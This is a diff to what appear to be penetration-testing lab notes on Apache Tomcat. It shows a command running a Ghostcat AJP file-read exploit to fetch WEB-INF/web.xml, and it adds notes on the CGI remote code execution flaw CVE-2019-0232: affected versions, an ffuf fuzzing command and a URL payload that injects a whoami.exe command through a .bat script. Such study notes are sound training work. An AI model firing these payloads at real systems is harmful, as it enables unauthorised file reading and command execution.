@@ -94,3 +94,13 @@ https://github.com/YDHCUI/CNVD-2020-10487-Tomcat-Ajp-lfi
 
 python2.7 tomcat-ajp.lfi.py app-dev.inlanefreight.local -p 8009 -f WEB-INF/web.xml
 ```
+# Tomcat CGI RCE - CVE-2019-0232
+Prerequisites:   
+Versions 9.0.0.M1 to 9.0.17, 8.5.0 to 8.5.39, and 7.0.0 to 7.0.93 of Tomcat are affected  
+Windows systems that have the enableCmdLineArguments feature enabled  
+```
+the default directory for CGI scripts is /cgi
+Fuzzing for a CGI script: ffuf -w /usr/share/dirb/wordlists/common.txt -u http://10.129.204.227:8080/cgi/FUZZ.bat
+
+http://10.129.204.227:8080/cgi/welcome.bat?&c%3A%5Cwindows%5Csystem32%5Cwhoami.exe
+```
